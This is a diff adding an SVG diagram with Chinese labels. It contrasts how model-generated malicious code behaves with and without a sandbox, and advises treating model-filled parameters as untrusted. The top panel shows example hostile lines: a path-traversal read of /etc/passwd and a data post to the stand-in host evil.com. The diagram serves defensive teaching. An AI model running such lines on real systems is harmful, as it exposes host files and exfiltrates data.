@@ -1,0 +1,58 @@
+<svg xmlns="http://www.w3.org/2000/svg" width="680" viewBox="0 0 680 384" role="img" aria-label="沙箱两种环境对照">
+  <title>同一段恶意代码在有无沙箱下的差别</title>
+  <desc>模型生成的代码要读宿主机文件、外传数据、死循环；没有沙箱时三行都生效，有沙箱时四道锁让代码执行了却什么也够不着。</desc>
+  <style>
+    :root {
+      --fg: #1f2328; --muted: #59636e; --border: #d0d7de; --surface: #f6f8fa;
+      --blue-bg: #ddf4ff; --blue-bd: #54aeff; --blue-fg: #0969da; --blue-sub: #0550ae;
+      --green-bg: #dafbe1; --green-bd: #4ac26b; --green-fg: #1a7f37; --green-sub: #116329;
+      --amber-bg: #fff8c5; --amber-bd: #d4a72c; --amber-fg: #9a6700; --amber-sub: #7d4e00;
+      --red-bg: #ffebe9; --red-bd: #ff8182; --red-fg: #cf222e; --red-sub: #a40e26;
+      --gray-bg: #f0f3f6; --gray-bd: #afb8c1; --gray-fg: #57606a; --gray-sub: #3d444d;
+      --teal-bg: #daf5f2; --teal-bd: #4ac7b8; --teal-fg: #0f766e; --teal-sub: #115e59;
+    }
+    @media (prefers-color-scheme: dark) {
+      :root {
+        --fg: #e6edf3; --muted: #9198a1; --border: #3d444d; --surface: #151b23;
+        --blue-bg: #122d44; --blue-bd: #388bfd; --blue-fg: #79c0ff; --blue-sub: #a5d6ff;
+        --green-bg: #12261a; --green-bd: #3fb950; --green-fg: #7ee787; --green-sub: #aff5b4;
+        --amber-bg: #2b200c; --amber-bd: #9e6a03; --amber-fg: #e3b341; --amber-sub: #f0cc7a;
+        --red-bg: #2d1315; --red-bd: #f85149; --red-fg: #ff7b72; --red-sub: #ffa198;
+        --gray-bg: #1c2128; --gray-bd: #484f58; --gray-fg: #8b949e; --gray-sub: #b1bac4;
+        --teal-bg: #0d2b28; --teal-bd: #2dd4bf; --teal-fg: #5eead4; --teal-sub: #99f6e4;
+      }
+    }
+    text { font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", "PingFang SC", "Microsoft YaHei", sans-serif; }
+    .th { font-size: 14px; font-weight: 500; fill: var(--fg); }
+    .t { font-size: 13px; font-weight: 400; fill: var(--fg); }
+    .ts { font-size: 12px; font-weight: 400; fill: var(--muted); }
+    .box { fill: var(--surface); stroke: var(--border); stroke-width: 0.5; }
+    .arr { fill: none; stroke: var(--muted); stroke-width: 1.5; marker-end: url(#arrowhead); }
+  </style>
+  <defs>
+    <marker id="arrowhead" viewBox="0 0 10 10" refX="8" refY="5" markerWidth="6" markerHeight="6" orient="auto-start-reverse">
+      <path d="M2 1L8 5L2 9" fill="none" stroke="var(--muted)" stroke-width="1.5" stroke-linecap="round" stroke-linejoin="round"/>
+    </marker>
+  </defs>
+
+  <text class="th" x="40" y="34">沙箱 = 隔离环境：代码照样跑，但够不着真实系统</text>
+  <rect class="box" x="40" y="50" width="600" height="52" rx="8"/>
+  <text class="ts" x="56" y="70" dominant-baseline="central">① open('../../etc/passwd')　② post('https://evil.com', data)</text>
+  <text class="ts" x="56" y="90" dominant-baseline="central">③ while True: pass</text>
+  <rect x="40" y="122" width="290" height="112" rx="10" fill="var(--red-bg)" stroke="var(--red-bd)" stroke-width="0.5"/>
+  <text class="th" x="56" y="144" dominant-baseline="central" fill="var(--red-fg)">没有沙箱</text>
+  <text class="ts" x="56" y="170" dominant-baseline="central" fill="var(--red-sub)">① 真读到宿主机文件</text>
+  <text class="ts" x="56" y="192" dominant-baseline="central" fill="var(--red-sub)">② 真连上 evil.com 外传</text>
+  <text class="ts" x="56" y="214" dominant-baseline="central" fill="var(--red-sub)">③ 主进程 CPU 吃满，卡死</text>
+  <rect x="350" y="122" width="290" height="112" rx="10" fill="var(--green-bg)" stroke="var(--green-bd)" stroke-width="0.5"/>
+  <text class="th" x="366" y="144" dominant-baseline="central" fill="var(--green-fg)">有沙箱</text>
+  <text class="ts" x="366" y="170" dominant-baseline="central" fill="var(--green-sub)">① 只读根 + 目录白名单</text>
+  <text class="ts" x="366" y="192" dominant-baseline="central" fill="var(--green-sub)">② 默认禁出网，连接失败</text>
+  <text class="ts" x="366" y="214" dominant-baseline="central" fill="var(--green-sub)">③ CPU 配额到限被 kill</text>
+  <text class="th" x="40" y="262">什么时候需要：模型生成的代码 / 参数能碰到什么</text>
+  <rect x="40" y="276" width="600" height="30" rx="8" fill="var(--amber-bg)" stroke="var(--amber-bd)" stroke-width="0.5"/>
+  <text class="th" x="340.0" y="291.0" text-anchor="middle" dominant-baseline="central" fill="var(--amber-fg)">要：执行模型代码 · 模型填的路径/URL/命令 · 第三方插件市场</text>
+  <rect x="40" y="312" width="600" height="30" rx="8" fill="var(--teal-bg)" stroke="var(--teal-bd)" stroke-width="0.5"/>
+  <text class="th" x="340.0" y="327.0" text-anchor="middle" dominant-baseline="central" fill="var(--teal-fg)">不要：纯计算 · URL 写死的只读查询</text>
+  <text class="ts" x="40" y="364">判断时多问一句：这个参数是模型填的还是我写死的？模型填的当不可信输入</text>
+</svg>
